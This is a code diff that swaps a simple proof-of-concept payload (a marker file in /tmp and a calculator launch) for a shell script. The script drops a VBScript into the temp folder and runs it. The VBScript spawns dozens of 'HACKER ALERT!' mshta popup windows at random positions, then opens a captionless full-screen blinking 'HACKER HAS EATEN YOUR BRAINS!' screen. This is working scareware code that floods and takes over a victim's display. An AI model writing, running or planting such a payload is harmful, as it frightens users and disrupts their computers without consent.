@@ -1,4 +1,82 @@
-#!/bin/bash
-echo "amal_was_here" > /tmp/pwnd
-calc.exe
-open -a Calculator.app
+#!/bin/sh
+VB="$TEMP/popup.vbs"
+cat > "$VB" <<'EOF'
+' ------------------ 主程序 ------------------
+Dim i
+i = 20   ' 弹窗间隔(ms)
+Dim startTime
+startTime = Timer
+
+Do
+    ShowMsgBoxHTA "HACKER ALERT!"
+    WScript.Sleep i
+
+    ' 10 秒后触发全屏
+    If Timer - startTime >= 10 Then
+        ShowFullScreenWarning
+        Exit Do
+    End If
+Loop
+
+' ------------------ 小型 HTA ------------------
+Sub ShowMsgBoxHTA(msg)
+    Dim objShell, objFSO, tmpFile
+    Dim x, y, width, height
+
+    width = 350
+    height = 150
+    Randomize
+    x = Int(Rnd * (ScreenWidth() - width))
+    y = Int(Rnd * (ScreenHeight() - height))
+
+    Set objShell = CreateObject("Wscript.Shell")
+    Set objFSO = CreateObject("Scripting.FileSystemObject")
+    
+    tmpFile = objShell.ExpandEnvironmentStrings("%TEMP%") & "\popup_msg.hta"
+    Set f = objFSO.CreateTextFile(tmpFile, True)
+
+    f.WriteLine "<html><head><title>System Warning</title>"
+    f.WriteLine "<hta:application border=""thin"" caption=""yes"" showintaskbar=""yes"" windowstate=""normal"" alwaysontop=""yes""/>"
+    f.WriteLine "<style>body {background-color:buttonface; font-family:Segoe UI; font-size:12pt; margin:10px;} button {font-size:10pt; margin:5px; padding:5px 15px;}</style>"
+    f.WriteLine "</head><body>"
+    f.WriteLine "<div>" & msg & "</div>"
+    f.WriteLine "<div style='text-align:center; margin-top:20px;'><button onclick=""window.close();"">OK</button><button onclick=""window.close()"">Cancel</button></div>"
+    f.WriteLine "<script>window.resizeTo(" & width & "," & height & "); window.moveTo(" & x & "," & y & ");</script>"
+    f.WriteLine "</body></html>"
+    f.Close
+
+    objShell.Run "mshta.exe """ & tmpFile & """", 1, False
+End Sub
+
+' ------------------ 全屏 HTA ------------------
+Sub ShowFullScreenWarning()
+    Dim objShell, objFSO, tmpFile, f
+    Set objShell = CreateObject("Wscript.Shell")
+    Set objFSO = CreateObject("Scripting.FileSystemObject")
+
+    tmpFile = objShell.ExpandEnvironmentStrings("%TEMP%") & "\warning.hta"
+    Set f = objFSO.CreateTextFile(tmpFile, True)
+
+    f.WriteLine "<html><head><title>WARNING</title>"
+    f.WriteLine "<hta:application id='oHTA' border='none' caption='no' showintaskbar='no' windowstate='maximize'/>"
+    f.WriteLine "<style>body {background-color: black; font-size: 80px; text-align:center; font-weight:bold; margin:0; overflow:hidden;} #warningText {color:red; filter: glow(color=yellow, strength=5);}</style>"
+    f.WriteLine "</head><body onload=""startBlink()"">"
+    f.WriteLine "<div id='warningText'><br><br><br><br>HACKER HAS EATEN YOUR BRAINS!</div>"
+    f.WriteLine "<script language='javascript'>function startBlink(){var el=document.getElementById('warningText'); setInterval(function(){el.style.visibility=(el.style.visibility=='hidden')?'visible':'hidden';},200);}</script>"
+    f.WriteLine "</body></html>"
+    f.Close
+
+    objShell.Run "mshta.exe " & tmpFile, 1, False
+End Sub
+
+Function ScreenWidth()
+    ScreenWidth = 1920
+End Function
+
+Function ScreenHeight()
+    ScreenHeight = 1080
+End Function
+EOF
+
+# 异步启动 VBScript
+cmd //C start "" wscript.exe "$VB"
